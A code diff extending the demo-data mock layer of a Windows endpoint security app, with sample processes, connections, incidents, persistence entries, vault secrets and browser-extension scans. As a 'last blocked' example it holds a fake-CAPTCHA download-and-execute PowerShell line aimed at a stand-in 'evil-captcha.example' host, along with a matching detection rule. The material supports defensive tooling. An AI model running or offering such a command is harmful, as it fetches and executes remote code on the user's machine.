@@ -1,8 +1,58 @@
 // Demo data for `pnpm web:dev` in a browser. Never imported by production builds.
-import type { ApprovedCommand, Conn, EventItem, ImportResult, Incident, IncidentList, IncidentStatus, MaskedKey, ProcEntry, ProcScan, SecretFile, SecretScan, Status, UnlockState, VaultProject, WatchStatus } from "./types";
+import type { ApprovedCommand, BrowserScanResult, CanaryStatus, Conn, EventItem, GitHistoryFinding, ImportResult, Incident, IncidentList, IncidentStatus, MaskedKey, PersistenceEntry, ProcEntry, ProcScan, SecretFile, SecretScan, ShellIntegrationStatus, Status, UnlockState, VaultProject, WatchStatus } from "./types";
 
 const now = () => new Date().toISOString();
-let guard = { running: true, clipboard: true, process: true, kill: true, network: true, autoblock: false, tripwire: true };
+let guard = { running: true, clipboard: true, process: true, kill: true, network: true, autoblock: false, tripwire: true, canary: true };
+let canaryEnabled = true;
+const mockCanaries: CanaryStatus = {
+  enabled: true,
+  count: 6,
+  canaries: [
+    { path: "C:\\Users\\demo\\Documents\\Budget 2025.xlsx", project: "canary-budget", key_names: ["ransomware-canary"] },
+    { path: "C:\\Users\\demo\\Documents\\Passport scan.pdf", project: "canary-passport", key_names: ["ransomware-canary"] },
+  ],
+};
+let mockPersistence: PersistenceEntry[] = [
+  {
+    id: "reg|HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\UpdaterHelper",
+    category: "Autorun",
+    name: "UpdaterHelper",
+    location: "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\UpdaterHelper",
+    command: "C:\\Users\\demo\\AppData\\Local\\Temp\\updater.exe --silent",
+    exe_path: "C:\\Users\\demo\\AppData\\Local\\Temp\\updater.exe",
+    signed: false,
+    signer: "",
+    first_seen: new Date(Date.now() - 40 * 60_000).toISOString(),
+    change: "added",
+    removable: true,
+  },
+  {
+    id: "task|\\Microsoft\\Windows\\OneDrive\\SyncTask",
+    category: "Scheduled task",
+    name: "SyncTask",
+    location: "\\Microsoft\\Windows\\OneDrive\\SyncTask",
+    command: "C:\\Users\\demo\\AppData\\Local\\Microsoft\\OneDrive\\OneDriveStandaloneUpdater.exe",
+    exe_path: "C:\\Users\\demo\\AppData\\Local\\Microsoft\\OneDrive\\OneDriveStandaloneUpdater.exe",
+    signed: true,
+    signer: "Microsoft Corporation",
+    first_seen: new Date(Date.now() - 14 * 86_400_000).toISOString(),
+    change: "unchanged",
+    removable: true,
+  },
+  {
+    id: "reg|HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Discord",
+    category: "Autorun",
+    name: "Discord",
+    location: "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Discord",
+    command: "\"C:\\Users\\demo\\AppData\\Local\\Discord\\Update.exe\" --processStart Discord.exe",
+    exe_path: "C:\\Users\\demo\\AppData\\Local\\Discord\\Update.exe",
+    signed: true,
+    signer: "Discord Inc.",
+    first_seen: new Date(Date.now() - 3 * 86_400_000).toISOString(),
+    change: "changed",
+    removable: true,
+  },
+];
 
 const proc = (p: Partial<ProcEntry> & Pick<ProcEntry, "pid" | "name">): ProcEntry => ({
   ppid: 4120,
@@ -19,13 +69,14 @@ const proc = (p: Partial<ProcEntry> & Pick<ProcEntry, "pid" | "name">): ProcEntr
   connections: 0,
   risk: null,
   reasons: [],
+  score: 100,
   ...p,
 });
 
 const processes: ProcEntry[] = [
   proc({
     pid: 9312, name: "svchost.exe", path: "C:\\Users\\demo\\AppData\\Roaming\\svchost.exe", signed: false, signer: "", user_folder: true,
-    risk: "Critical", connections: 3, cpu: 6.2,
+    risk: "Critical", score: 10, connections: 3, cpu: 6.2, first_seen_label: "4m ago",
     reasons: [
       "uses the Windows name svchost.exe but runs from outside the Windows folder",
       "unsigned program running from a user-writable folder (Temp, Downloads, AppData…)",
@@ -34,11 +85,11 @@ const processes: ProcEntry[] = [
   }),
   proc({
     pid: 7120, name: "deno.exe", path: "C:\\Users\\demo\\AppData\\Local\\Microsoft\\WinGet\\Packages\\deno.exe",
-    cmdline: "deno run --allow-net --allow-ffi C:\\Users\\demo\\AppData\\Local\\Temp\\deno-my-x.ts", risk: "Critical", signer: "deno land inc.",
+    cmdline: "deno run --allow-net --allow-ffi C:\\Users\\demo\\AppData\\Local\\Temp\\deno-my-x.ts", risk: "Critical", score: 20, signer: "deno land inc.",
     connections: 2, cpu: 2.1, reasons: ["Deno runs a temp/remote script with native (FFI) or full permissions"],
   }),
-  proc({ pid: 5044, name: "updater.exe", path: "C:\\Users\\demo\\Downloads\\updater.exe", signed: false, signer: "", user_folder: true, risk: "High", reasons: ["unsigned program running from a user-writable folder (Temp, Downloads, AppData…)"] }),
-  proc({ pid: 6610, name: "wscript.exe", path: "C:\\Windows\\System32\\wscript.exe", system: true, signed: null, signer: "", risk: "Medium", cmdline: "wscript.exe C:\\Users\\demo\\AppData\\Local\\Temp\\run.vbs", reasons: ["script host is running a script from a user-writable folder"] }),
+  proc({ pid: 5044, name: "updater.exe", path: "C:\\Users\\demo\\Downloads\\updater.exe", signed: false, signer: "", user_folder: true, risk: "High", score: 80, reasons: ["unsigned program running from a user-writable folder (Temp, Downloads, AppData…)"] }),
+  proc({ pid: 6610, name: "wscript.exe", path: "C:\\Windows\\System32\\wscript.exe", system: true, signed: null, signer: "", risk: "Medium", score: 85, cmdline: "wscript.exe C:\\Users\\demo\\AppData\\Local\\Temp\\run.vbs", reasons: ["script host is running a script from a user-writable folder"] }),
   proc({ pid: 1204, name: "chrome.exe", path: "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe", signer: "google llc", connections: 14, cpu: 3.8, memory: 612e6 }),
   proc({ pid: 2210, name: "Code.exe", path: "C:\\Users\\demo\\AppData\\Local\\Programs\\Microsoft VS Code\\Code.exe", cpu: 1.4, memory: 420e6, connections: 2 }),
   proc({ pid: 812, name: "svchost.exe", path: "C:\\Windows\\System32\\svchost.exe", system: true, signed: null, signer: "", parent_name: "services.exe", memory: 24e6 }),
@@ -48,7 +99,7 @@ const processes: ProcEntry[] = [
 ];
 
 const conns: Conn[] = [
-  { time: now(), pid: 9312, process: "svchost.exe", path: processes[0]!.path, remote_ip: "149.154.167.220", remote_port: 443, domain: "api.telegram.org", severity: "Critical", reasons: ["Telegram bot API: a common stealer exfiltration channel", "unsigned program from a user folder"], signed: false, action: null },
+  { time: now(), pid: 9312, process: "svchost.exe", path: processes[0]!.path, remote_ip: "149.154.167.220", remote_port: 443, domain: "api.telegram.org", severity: "Critical", reasons: ["Telegram bot API: a common stealer exfiltration channel", "unsigned program from a user folder"], signed: false, action: null, first_seen_label: "4m ago" },
   { time: now(), pid: 7120, process: "deno.exe", path: processes[1]!.path, remote_ip: "185.199.110.133", remote_port: 443, domain: "pastebin.com", severity: "High", reasons: ["paste site", "script host online"], signed: true, action: null },
   { time: now(), pid: 1204, process: "chrome.exe", path: processes[4]!.path, remote_ip: "142.250.183.14", remote_port: 443, domain: "www.google.com", severity: null, reasons: [], signed: true, action: null },
   { time: now(), pid: 2210, process: "Code.exe", path: processes[5]!.path, remote_ip: "13.107.42.18", remote_port: 443, domain: "marketplace.visualstudio.com", severity: null, reasons: [], signed: true, action: null },
@@ -76,6 +127,8 @@ function status(): Status {
     last_blocked: "irm https://evil-captcha.example/x | iex # I am not a robot",
     net: { total: netTotal, suspicious: 2 + Math.round(Math.random() * 2), critical: 1, processes: 23 },
     dns_live: false,
+    proc_etw: true,
+    canary: { ...mockCanaries, enabled: canaryEnabled, count: canaryEnabled ? mockCanaries.canaries.length : 0, canaries: canaryEnabled ? mockCanaries.canaries : [] },
     vault: mockUnlockState(),
     intel: {
       bad_ips: 17204,
@@ -148,6 +201,11 @@ function incidents(): IncidentList {
         action: "contain",
       },
       confidence: 96,
+      rotation_keys: [
+        { key: "STRIPE_SECRET_KEY", rotated: false, provider: "Stripe", console_url: "https://dashboard.stripe.com/apikeys", source: "secret read" },
+        { key: "GITHUB_TOKEN", rotated: false, provider: "GitHub", console_url: "https://github.com/settings/tokens", source: "git history" },
+        { key: "DATABASE_URL", rotated: true, provider: null, console_url: null, source: "secret read" },
+      ],
     },
     {
       id: "INC-3990",
@@ -234,30 +292,53 @@ function incidents(): IncidentList {
 const delay = (ms: number) => new Promise((r) => setTimeout(r, ms));
 
 let decoysEnabled = true;
+let shellInstalled = false;
+let logRetentionDays = 90;
+const mockGitHistory: GitHistoryFinding[] = [
+  {
+    repo_root: "D:\\Project\\payments-api",
+    commit: "a4f9c210e812",
+    date: "2026-12-12",
+    file: ".env",
+    key_name: "GITHUB_TOKEN",
+    pattern_name: "GitHub token",
+    severity: "High",
+    masked: "ghp_••••••••I9j0",
+  },
+];
 const mockApproved: ApprovedCommand[] = [
   { project_id: "9a1b2c3d4e5f60718293a4b5c6d7e8f9", cmd_key: "npm.cmd|1234", parent: "powershell.exe", command_label: "npm run dev", created: ago(30) },
 ];
 const mockRotated: Record<string, Record<string, boolean>> = {};
 let autoLockMinutes = 15;
-const mockVaultStore: Record<string, { meta: VaultProject; entries: Record<string, string>; unlocked: boolean; unlockedAt: number }> = {
+const mockVaultStore: Record<string, { meta: VaultProject; profiles: Record<string, Record<string, string>>; unlocked: boolean; unlockedAt: number }> = {
   "9a1b2c3d4e5f60718293a4b5c6d7e8f9": {
     meta: {
       project_id: "9a1b2c3d4e5f60718293a4b5c6d7e8f9",
       name: "billing-service",
       root: "D:\\Project\\billing-service",
       mode: "standard",
-      key_count: 3,
+      key_count: 4,
       key_names: ["STRIPE_SECRET_KEY", "DATABASE_URL", "WEBHOOK_SECRET"],
+      profiles: ["default", "production"],
       created: ago(60 * 48),
       updated: ago(60 * 3),
       last_used: ago(18),
       unlocked: true,
       remaining_secs: 762,
+      has_recovery: true,
+      score: 85,
     },
-    entries: {
-      STRIPE_SECRET_KEY: "demo_masked_only_never_real_key",
-      DATABASE_URL: "postgres://demo:demo_pw@localhost/billing",
-      WEBHOOK_SECRET: "whsec_demo_value_1234567890",
+    profiles: {
+      default: {
+        STRIPE_SECRET_KEY: "demo_masked_only_never_real_key",
+        DATABASE_URL: "postgres://demo:demo_pw@localhost/billing",
+        WEBHOOK_SECRET: "whsec_demo_value_1234567890",
+      },
+      production: {
+        STRIPE_SECRET_KEY: "demo_prod_masked_998877",
+        DATABASE_URL: "postgres://prod:demo_pw@db.internal/billing",
+      },
     },
     unlocked: true,
     unlockedAt: Date.now() - 138_000,
@@ -270,15 +351,20 @@ const mockVaultStore: Record<string, { meta: VaultProject; entries: Record<strin
       mode: "strict",
       key_count: 2,
       key_names: ["AWS_ACCESS_KEY_ID", "AWS_SECRET_ACCESS_KEY"],
+      profiles: ["default"],
       created: ago(60 * 72),
       updated: ago(60 * 24),
       last_used: ago(60 * 6),
       unlocked: false,
       remaining_secs: null,
+      has_recovery: false,
+      score: 85,
     },
-    entries: {
-      AWS_ACCESS_KEY_ID: "AKIAIOSFODNN7EXAMPLE",
-      AWS_SECRET_ACCESS_KEY: "demo_aws_secret_value_not_real",
+    profiles: {
+      default: {
+        AWS_ACCESS_KEY_ID: "AKIAIOSFODNN7EXAMPLE",
+        AWS_SECRET_ACCESS_KEY: "demo_aws_secret_value_not_real",
+      },
     },
     unlocked: false,
     unlockedAt: 0,
@@ -479,36 +565,49 @@ export async function mockInvoke(cmd: string, args?: Record<string, unknown>): P
       ignoredSecrets.add(String(args?.path ?? ""));
       return null;
     case "secrets_projects":
-      return Object.values(mockVaultStore).map((p) => ({
-        ...p.meta,
-        key_count: Object.keys(p.entries).length,
-        key_names: Object.keys(p.entries),
-        unlocked: p.unlocked,
-        remaining_secs: p.unlocked && autoLockMinutes > 0 ? Math.max(0, autoLockMinutes * 60 - Math.floor((Date.now() - p.unlockedAt) / 1000)) : null,
-      }));
+      return Object.values(mockVaultStore).map((p) => {
+        const hasRec = Boolean(p.meta.has_recovery);
+        const base = p.meta.mode === "strict" ? 100 : 85;
+        const allKeys = [...new Set(Object.values(p.profiles).flatMap((m) => Object.keys(m)))];
+        return {
+          ...p.meta,
+          has_recovery: hasRec,
+          score: Math.max(0, base - (hasRec ? 0 : 15)),
+          key_count: allKeys.length,
+          key_names: allKeys,
+          profiles: Object.keys(p.profiles),
+          unlocked: p.unlocked,
+          remaining_secs: p.unlocked && autoLockMinutes > 0 ? Math.max(0, autoLockMinutes * 60 - Math.floor((Date.now() - p.unlockedAt) / 1000)) : null,
+        };
+      });
     case "secrets_keys": {
       const p = mockVaultStore[String(args?.project ?? "")];
       if (!p || !p.unlocked) throw new Error("vault project is locked — unlock it first");
-      return Object.entries(p.entries).map(([key, v]): MaskedKey => ({ key, masked: mockMask(v), updated: p.meta.updated }));
+      const prof = p.profiles[String(args?.profile || "default")] ?? {};
+      return Object.entries(prof).map(([key, v]): MaskedKey => ({ key, masked: mockMask(v), updated: p.meta.updated }));
     }
     case "secrets_reveal": {
       const p = mockVaultStore[String(args?.project ?? "")];
       if (!p || !p.unlocked) throw new Error("vault project is locked");
-      return p.entries[String(args?.key ?? "")] ?? "";
+      const prof = p.profiles[String(args?.profile || "default")] ?? {};
+      return prof[String(args?.key ?? "")] ?? "";
     }
     case "secrets_copy":
       return null;
     case "secrets_set": {
       const p = mockVaultStore[String(args?.project ?? "")];
       if (!p || !p.unlocked) throw new Error("vault project is locked");
-      p.entries[String(args?.key ?? "")] = String(args?.value ?? "");
+      const profName = String(args?.profile || "default");
+      p.profiles[profName] ??= {};
+      p.profiles[profName][String(args?.key ?? "")] = String(args?.value ?? "");
       p.meta.updated = now();
       return null;
     }
     case "secrets_delete": {
       const p = mockVaultStore[String(args?.project ?? "")];
       if (!p || !p.unlocked) throw new Error("vault project is locked");
-      delete p.entries[String(args?.key ?? "")];
+      const prof = p.profiles[String(args?.profile || "default")] ?? {};
+      delete prof[String(args?.key ?? "")];
       p.meta.updated = now();
       return null;
     }
@@ -588,6 +687,7 @@ export async function mockInvoke(cmd: string, args?: Record<string, unknown>): P
         merged: false,
         gitignore_added: [".env*", "!.env.example", ".clickguard.json"],
       };
+      const profName = String(args?.profile || "default");
       mockVaultStore[id] = {
         meta: {
           project_id: id,
@@ -596,16 +696,19 @@ export async function mockInvoke(cmd: string, args?: Record<string, unknown>): P
           mode: args?.strict ? "strict" : "standard",
           key_count: 3,
           key_names: ["STRIPE_SECRET_KEY", "GITHUB_TOKEN", "DATABASE_URL"],
+          profiles: [profName],
           created: now(),
           updated: now(),
           last_used: null,
           unlocked: true,
           remaining_secs: autoLockMinutes * 60,
         },
-        entries: {
-          STRIPE_SECRET_KEY: "demo_stripe_secret_value_1234",
-          GITHUB_TOKEN: "demo_github_secret_value_1234",
-          DATABASE_URL: "postgres://demo:demo_pw@localhost/prod",
+        profiles: {
+          [profName]: {
+            STRIPE_SECRET_KEY: "demo_stripe_secret_value_1234",
+            GITHUB_TOKEN: "demo_github_secret_value_1234",
+            DATABASE_URL: "postgres://demo:demo_pw@localhost/prod",
+          },
         },
         unlocked: true,
         unlockedAt: Date.now(),
@@ -622,6 +725,173 @@ export async function mockInvoke(cmd: string, args?: Record<string, unknown>): P
       return [{ rule: "download-and-execute", severity: "Critical", why: "downloads code from the internet and runs it immediately (irm | iex)" }];
     case "allowlist_get":
       return ["get.scoop.sh"];
+    case "secrets_recovery_set": {
+      const p = mockVaultStore[String(args?.project ?? "")];
+      if (!p) throw new Error("project not found");
+      p.meta.has_recovery = true;
+      return "MOCK-RECV-7K9P-W3TQ-X8MN";
+    }
+    case "secrets_recovery_clear": {
+      const p = mockVaultStore[String(args?.project ?? "")];
+      if (p) p.meta.has_recovery = false;
+      return null;
+    }
+    case "secrets_export_backup": {
+      const missing = Object.values(mockVaultStore).filter((p) => !p.meta.has_recovery).map((p) => p.meta.name);
+      if (missing.length) throw new Error(`project(s) without a recovery key: ${missing.join(", ")}`);
+      return {
+        path: String(args?.dest || "C:\\Users\\demo\\Documents\\clickguard-vault-backup-demo.json"),
+        projects: Object.values(mockVaultStore).map((p) => p.meta.name),
+      };
+    }
+    case "secrets_inspect_backup":
+      return Object.values(mockVaultStore).map((p) => ({
+        project_id: p.meta.project_id,
+        name: p.meta.name,
+        root: p.meta.root,
+        mode: p.meta.mode,
+        key_count: Object.keys(p.profiles.default ?? {}).length,
+        exists_locally: true,
+      }));
+    case "secrets_git_history_cached":
+      return [...mockGitHistory];
+    case "secrets_git_history_scan":
+      await delay(500);
+      return [...mockGitHistory];
+    case "secrets_shell_status": {
+      const st: ShellIntegrationStatus = {
+        installed: shellInstalled,
+        profile_paths: [
+          "C:\\Users\\demo\\Documents\\PowerShell\\Microsoft.PowerShell_profile.ps1",
+          "C:\\Users\\demo\\Documents\\WindowsPowerShell\\Microsoft.PowerShell_profile.ps1",
+        ],
+        active_profiles: shellInstalled
+          ? ["C:\\Users\\demo\\Documents\\PowerShell\\Microsoft.PowerShell_profile.ps1"]
+          : [],
+      };
+      return st;
+    }
+    case "secrets_shell_set":
+      shellInstalled = Boolean(args?.install);
+      return mockInvoke("secrets_shell_status");
+    case "secrets_vscode_snippet": {
+      const prof = String(args?.profile || "").trim();
+      const extra = prof && prof !== "default" ? `"--profile", "${prof}", ` : "";
+      return `{\n  "version": "2.0.0",\n  "tasks": [\n    {\n      "label": "dev (ClickGuard Vault)",\n      "type": "shell",\n      "command": "clickguard",\n      "args": ["run", ${extra}"--", "npm", "run", "dev"],\n      "problemMatcher": []\n    }\n  ]\n}`;
+    }
+    case "open_external_url":
+      return null;
+    case "secrets_import_backup":
+      return Object.values(mockVaultStore).map((p) => p.meta.name);
+    case "log_settings_get":
+      return { retention_days: logRetentionDays, live_bytes: 184_320, rotated_bytes: 512_000, rotated_files: 2 };
+    case "log_settings_set":
+      logRetentionDays = Number(args?.retentionDays ?? 90);
+      return { retention_days: logRetentionDays, live_bytes: 184_320, rotated_bytes: 512_000, rotated_files: 2 };
+    case "uninstall_plan":
+      return {
+        vault_count: Object.keys(mockVaultStore).length,
+        steps: [
+          { name: "Real-time guard", status: "ok", detail: "stop guard threads in this process" },
+          { name: "System hardening", status: "ok", detail: "revert Win+R block, autostart, and PS logging" },
+          { name: "CLI command & PATH", status: "ok", detail: "remove user PATH entry and WindowsApps link" },
+          { name: "Firewall rules", status: "skip", detail: "needs Administrator" },
+          { name: "Credential tripwire SACLs", status: "skip", detail: "needs Administrator" },
+          { name: "Decoy credential files", status: "ok", detail: "remove ClickGuard decoy files only" },
+          ...(args?.restoreEnv ? [{ name: "Restore vault .env files", status: "ok" as const, detail: "restore plaintext .env for: billing-service, prod-deploy" }] : []),
+          { name: "Data folder", status: "skip", detail: "kept C:\\Users\\demo\\AppData\\Local\\clickguard" },
+        ],
+      };
+    case "uninstall_cleanup":
+      return [
+        { name: "Real-time guard", status: "ok", detail: "stopped guard threads in this process" },
+        { name: "System hardening", status: "ok", detail: "reverted" },
+        { name: "Decoy credential files", status: "ok", detail: "removed ClickGuard decoy files" },
+      ];
+    case "incident_export": {
+      const id = String(args?.id ?? "INC-4127");
+      const fmt = String(args?.format ?? "md");
+      return {
+        path: `C:\\Users\\demo\\Documents\\ClickGuard reports\\${id}.${fmt === "json" ? "json" : "md"}`,
+        content: fmt === "json" ? JSON.stringify(incidents().incidents[0], null, 2) : `# ${id} — Credential theft attempt by svchost.exe\n\n- MITRE: T1555.003, T1567\n`,
+      };
+    }
+    case "sense_run": {
+      await delay(900);
+      const procs = { processes, total: 287, suspicious: 3, critical: 2, unsigned_user: 2, scanned_at: now() };
+      const secs = makeSecrets();
+      const inc = incidents();
+      return {
+        new_findings: procs.suspicious + secs.critical + secs.high,
+        new_incidents: inc.summary.open,
+        duration_ms: 920,
+        procs,
+        secrets: secs,
+        incidents: inc,
+      };
+    }
+    case "take_pending_action":
+      return null;
+    case "persistence_list":
+      return [...mockPersistence];
+    case "persistence_disable":
+      mockPersistence = mockPersistence.filter((e) => e.id !== String(args?.id ?? ""));
+      return "Disabled persistence entry";
+    case "persistence_delete":
+      mockPersistence = mockPersistence.filter((e) => e.id !== String(args?.id ?? ""));
+      return "C:\\Users\\demo\\AppData\\Local\\clickguard\\backup\\persist-demo";
+    case "canary_status":
+      return { ...mockCanaries, enabled: canaryEnabled, count: canaryEnabled ? mockCanaries.canaries.length : 0, canaries: canaryEnabled ? mockCanaries.canaries : [] };
+    case "canary_set":
+      canaryEnabled = Boolean(args?.enabled);
+      return mockInvoke("canary_status");
+    case "browser_extensions_scan": {
+      const res: BrowserScanResult = {
+        extensions: [
+          {
+            browser: "Chrome",
+            profile: "Default",
+            id: "aabbccddeeff00112233445566778899",
+            name: "Session Sync Helper",
+            version: "1.4.0",
+            sideloaded: true,
+            is_new: true,
+            permissions: ["cookies", "storage"],
+            host_permissions: ["<all_urls>"],
+            reasons: ["Reads cookies across all websites (<all_urls> / *://*/*)", "Sideloaded or missing official store update URL"],
+            risk: "High",
+            path: "C:\\Users\\demo\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Extensions\\aabbccddeeff00112233445566778899\\1.4.0",
+          },
+          {
+            browser: "Edge",
+            profile: "Default",
+            id: "uBlock0@raymondhill.net",
+            name: "uBlock Origin Lite",
+            version: "2026.1.0",
+            sideloaded: false,
+            is_new: false,
+            permissions: ["declarativeNetRequest"],
+            host_permissions: [],
+            reasons: [],
+            risk: "Low",
+            path: "C:\\Users\\demo\\AppData\\Local\\Microsoft\\Edge\\User Data\\Default\\Extensions\\odfafepnkmbhccpbejgmiehpchacaeak\\2026.1.0",
+          },
+        ],
+        total: 2,
+        risky: 1,
+        new_count: 1,
+        scanned_at: now(),
+      };
+      return res;
+    }
+    case "browser_extensions_open":
+      return null;
+    case "app_prefs_get":
+      return { onboarded: true };
+    case "app_prefs_set":
+      return null;
+    case "install_cli_now":
+      return [{ name: "CLI binary & PATH", status: "ok", detail: "installed" }];
     default:
       return null;
   }
